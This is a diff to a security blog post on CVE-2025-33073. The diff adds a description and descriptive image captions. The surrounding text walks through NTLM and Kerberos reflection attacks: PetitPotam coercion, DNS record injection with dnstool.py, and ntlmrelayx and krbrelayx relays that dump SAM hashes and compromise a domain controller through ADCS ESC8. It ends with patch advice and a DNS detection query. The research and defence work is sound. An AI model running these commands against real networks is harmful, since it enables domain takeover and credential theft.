@@ -1,5 +1,6 @@
 ---
 title: "Sysadmins in Shambles (CVE-2025-33073)"
+description: "Exploitation scenarios for CVE-2025-33073: reflecting NTLM and Kerberos authentication, and relaying to ADCS."
 authors: [zavier]
 ---
 
@@ -53,7 +54,7 @@ The `PALACE-DC.jess.kingdom` domain controller has SMB signing enabled, and serv
 
 Furthermore, the DC has Active Directory Certificate Services (ADCS) installed and is vulnerable to `ESC8`.
 
-![ctx](../assets/img/sysadmin/a4d122baa97922b1b76a927ba6ad855b.png)
+![nxc smb output showing SMB signing disabled on SCRIPTORIUM and enabled on PALACE-DC](../assets/img/sysadmin/a4d122baa97922b1b76a927ba6ad855b.png)
 
 The attacker's IP address is: `198.51.100.5`.
 
@@ -75,7 +76,7 @@ To register the DNS record, we can use [dnstool.py](https://github.com/dirkjanm/
 /opt/tools/krbrelayx/dnstool.py -u 'jess.kingdom\Doros_ARCHIVON' -p 'bO3n21E6rc' 10.3.20.31 -a 'add' -r 'localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA' -d '198.51.100.5'
 ```
 
-![](../assets/img/sysadmin/4bc6c836aad19d1fc0d0f88818028ae6.png)
+![dnstool.py successfully adding the malicious localhost DNS record pointing to 198.51.100.5](../assets/img/sysadmin/4bc6c836aad19d1fc0d0f88818028ae6.png)
 
 Alternatively, we may register the DNS record for the particular machine:
 
@@ -83,7 +84,7 @@ Alternatively, we may register the DNS record for the particular machine:
 /opt/tools/krbrelayx/dnstool.py -u 'jess.kingdom\Doros_ARCHIVON' -p 'bO3n21E6rc' 10.3.20.31 -a 'add' -r 'scriptorium1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA' -d '198.51.100.5'
 ```
 
-![](../assets/img/sysadmin/45eb12f51268946ed8d81899b105d65d.png)
+![dnstool.py successfully adding the malicious scriptorium DNS record pointing to 198.51.100.5](../assets/img/sysadmin/45eb12f51268946ed8d81899b105d65d.png)
 
 After waiting for the DNS record to propagate, we can verify that the DNS record has been created:
 
@@ -107,9 +108,9 @@ In a typical NTLM relay scenario, you could always coerce SMB authentication fro
 
 Attempting to perform the relay traditionally will result in an authentication failure, as the target machine will attempt to authenticate to itself, which is not possible:
 
-![](../assets/img/sysadmin/73bb8be82cadc18208525c84f0a9234f.png)
+![PetitPotam coercing SCRIPTORIUM to authenticate to the attacker IP 198.51.100.5 and reporting Attack worked!](../assets/img/sysadmin/73bb8be82cadc18208525c84f0a9234f.png)
 
-![](../assets/img/sysadmin/5cb10b642304f7dc98b5d73b20d7018e.png)
+![ntlmrelayx failing to authenticate as SCRIPTORIUM$ when relaying SCRIPTORIUM back to itself over SMB](../assets/img/sysadmin/5cb10b642304f7dc98b5d73b20d7018e.png)
 
 However, coercing authentication to the maliciously crafted DNS name will "trick" the target machine into thinking that it's authenticating to itself locally. Furthermore, a `SYSTEM` token will be used to authenticate, which will allow us to perform a SAM dump.
 
@@ -117,13 +118,13 @@ However, coercing authentication to the maliciously crafted DNS name will "trick
 /opt/tools/PetitPotam/PetitPotam.py -d 'jess.kingdom' -u 'Doros_ARCHIVON' -p 'bO3n21E6rc' localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA SCRIPTORIUM.jess.kingdom
 ```
 
-![](../assets/img/sysadmin/996bb389b60b87f2d8c7ea59625199b4.png)
+![PetitPotam coercing SCRIPTORIUM to authenticate to the malicious localhost DNS name and reporting Attack worked!](../assets/img/sysadmin/996bb389b60b87f2d8c7ea59625199b4.png)
 
 ```
 ntlmrelayx.py -t "smb://SCRIPTORIUM.jess.kingdom" -smb2support
 ```
 
-![](../assets/img/sysadmin/e2f4bbf744f90409282c62cb47eaee7f.png)
+![ntlmrelayx successfully relaying SCRIPTORIUM to itself over SMB and dumping its local SAM hashes](../assets/img/sysadmin/e2f4bbf744f90409282c62cb47eaee7f.png)
 
 ## Reflecting Kerberos?
 
@@ -131,9 +132,9 @@ In the case that NTLM authentication is disabled on the forest, we can still use
 
 Attempting to relay Kerberos authentication using the `localhost` DNS record will not work as mentioned earlier.
 
-![](../assets/img/sysadmin/dc582dc300d2d9654831f19cedef4211.png)
+![PetitPotam coercing SCRIPTORIUM with the malicious localhost DNS name for the Kerberos relay attempt](../assets/img/sysadmin/dc582dc300d2d9654831f19cedef4211.png)
 
-![](../assets/img/sysadmin/54fb610dacfd1ccb4383fb0433c01401.png)
+![krbrelayx receiving a connection from SCRIPTORIUM at 10.3.20.21 but making no further progress](../assets/img/sysadmin/54fb610dacfd1ccb4383fb0433c01401.png)
 
 Instead, we need to use the malicious DNS record that we created for the specific machine (`SCRIPTORIUM1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA`):
 
@@ -141,13 +142,13 @@ Instead, we need to use the malicious DNS record that we created for the specifi
 /opt/tools/PetitPotam/PetitPotam.py -d 'jess.kingdom' -u 'Doros_ARCHIVON' -p 'bO3n21E6rc' SCRIPTORIUM1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA SCRIPTORIUM.jess.kingdom
 ```
 
-![](../assets/img/sysadmin/9bde1d96aa87571714d805c247cc5a0f.png)
+![PetitPotam coercing SCRIPTORIUM to authenticate to the malicious SCRIPTORIUM DNS name and reporting Attack worked!](../assets/img/sysadmin/9bde1d96aa87571714d805c247cc5a0f.png)
 
 ```
 /opt/tools/krbrelayx/krbrelayx.py -t 'SCRIPTORIUM.jess.kingdom' -smb2support
 ```
 
-![](../assets/img/sysadmin/51c4c28a026c5ee942446981394f79bc.png)
+![krbrelayx relaying Kerberos authentication from SCRIPTORIUM back to itself and dumping its local SAM hashes](../assets/img/sysadmin/51c4c28a026c5ee942446981394f79bc.png)
 
 ## Reflecting to HTTP (ADCS)
 
@@ -159,7 +160,7 @@ If we attempt the same relay to the domain controller, we will not be able to pe
 /opt/tools/krbrelayx/dnstool.py -u 'jess.kingdom\Doros_ARCHIVON' -p 'bO3n21E6rc' 10.3.20.31 -a 'add' -r 'palace-dc1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA' -d '198.51.100.5'
 ```
 
-![](../assets/img/sysadmin/Yet05Qi.png)
+![krbrelayx relay to SMB on PALACE-DC failing because the target server enforces signing](../assets/img/sysadmin/Yet05Qi.png)
 
 Traditionally, it's not been possible to abuse ESC8 to compromise the Certificate Authority (CA) as the HTTP enrollment endpoint is on the CA - and that would be a violation of the "no self-relay" rule. 
 
@@ -173,7 +174,7 @@ Using the same technique as before, we can coerce Kerberos authentication to the
 /opt/tools/PetitPotam/PetitPotam.py -d 'jess.kingdom' -u 'Doros_ARCHIVON' -p 'bO3n21E6rc' palace-dc1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA palace-dc.jess.kingdom
 ```
 
-![](../assets/img/sysadmin/1.jpg)
+![PetitPotam coercing PALACE-DC to authenticate to the malicious palace-dc DNS name and reporting Attack worked!](../assets/img/sysadmin/1.jpg)
 
 Now, we can relay the Kerberos authentication to the domain controller's HTTP enrollment endpoint using `krbrelayx.py`:
 
@@ -181,11 +182,11 @@ Now, we can relay the Kerberos authentication to the domain controller's HTTP en
 /opt/tools/krbrelayx/krbrelayx.py --target 'http://PALACE-DC.jess.kingdom/certsrv/certfnsh.asp' --adcs --template 'DomainController' --victim 'PALACE-DC$'
 ```
 
-![](../assets/img/sysadmin/2.jpg)
+![krbrelayx relaying PALACE-DC to its own HTTP enrollment endpoint and saving a certificate as PALACE-DC$.pfx](../assets/img/sysadmin/2.jpg)
 
 Using the generated certificate, we can very simply compromise the forest (as the `CA` is also the `DC`).
 
-![](../assets/img/sysadmin/3.jpg)
+![nxc smb authenticating to PALACE-DC with the PALACE-DC$ certificate and dumping the krbtgt hash from NTDS](../assets/img/sysadmin/3.jpg)
 
 ### Relaying to Domain Machines
 
@@ -197,7 +198,7 @@ As the target endpoint is the `CA` (`palace-dc`), the DNS string must be: `palac
 /opt/tools/PetitPotam/PetitPotam.py -d 'jess.kingdom' -u 'Doros_ARCHIVON' -p 'bO3n21E6rc' palace-dc1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA SCRIPTORIUM.jess.kingdom
 ```
 
-![](../assets/img/sysadmin/20d83fa61526390953f13652cbaec77c.png)
+![PetitPotam coercing SCRIPTORIUM to authenticate to the malicious palace-dc DNS name and reporting Attack worked!](../assets/img/sysadmin/20d83fa61526390953f13652cbaec77c.png)
 
 The `--victim` flag is used to specify the account name used in the certificate, as the `ntlmrelayx.py` library may fail to determine the correct account name to use in the certificate. In this case, we will use `SCRIPTORIUM$` as the victim account.
 
@@ -205,11 +206,11 @@ The `--victim` flag is used to specify the account name used in the certificate,
 /opt/tools/krbrelayx/krbrelayx.py --target 'https://PALACE-DC.jess.kingdom/certsrv/certfnsh.asp' --adcs --template 'Machine' --victim 'SCRIPTORIUM$'
 ```
 
-![](../assets/img/sysadmin/10796a351068cd7270c7d4427588f118.png)
+![krbrelayx relaying SCRIPTORIUM to the PALACE-DC HTTPS enrollment endpoint and saving SCRIPTORIUM$.pfx](../assets/img/sysadmin/10796a351068cd7270c7d4427588f118.png)
 
 And similarly, this certificate can be used to compromise the `SCRIPTORIUM` machine using [S4U2self](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-sfu/02636893-7a1f-4357-af9a-b672e3e3de13):
 
-![](../assets/img/sysadmin/e99c74a91d192594f258c71bb09431c8.png)
+![nxc smb using the SCRIPTORIUM$ certificate to impersonate Administrator through S4U and dump SAM hashes](../assets/img/sysadmin/e99c74a91d192594f258c71bb09431c8.png)
 
 ## Summary & Patches
 
@@ -241,4 +242,4 @@ Alternatively, you may opt to create alerts for DNS queries against any hostname
 (dns.question.type : "A" and dns.question.name : *1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA*)
 ```
 
-![](../assets/img/sysadmin/90c7ce91334c42784c0f8f5918467df2.png)
+![Elastic log entries showing DNS A queries for the malicious SCRIPTORIUM and palace-dc hostnames, highlighted in yellow](../assets/img/sysadmin/90c7ce91334c42784c0f8f5918467df2.png)
